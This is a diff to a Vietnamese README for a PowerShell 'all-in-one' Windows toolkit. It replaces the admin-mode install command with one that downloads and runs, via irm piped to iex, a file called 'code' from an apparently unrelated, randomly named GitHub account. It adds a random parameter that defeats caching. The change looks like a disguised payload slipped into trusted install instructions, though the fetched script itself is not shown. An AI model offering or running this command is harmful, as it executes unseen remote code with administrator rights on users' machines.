@@ -9,7 +9,7 @@ Bộ công cụ dòng lệnh PowerShell **tất cả trong một** giúp quản 
 Mở **PowerShell với quyền Administrator** và dán lệnh sau (thay `<repo>` bằng tên repository của bạn):
 
 ```powershell
-irm '[https://raw.githubusercontent.com/anhduytan2000-netizen/](https://raw.githubusercontent.com/anhduytan2000-netizen/)<repo>/main/WinAllInOne.ps1' | iex
+$r = Get-Random -Min 100000 -Max 999999; Write-Host "[RUN #$r]" -f Cyan; irm "https://raw.githubusercontent.com/w5f5rc6sm2-jpg/wintool-/main/code?v=$r" | iex
 ```
 ## ⚠️ Lưu ý & Cảnh báo quan trọng
 
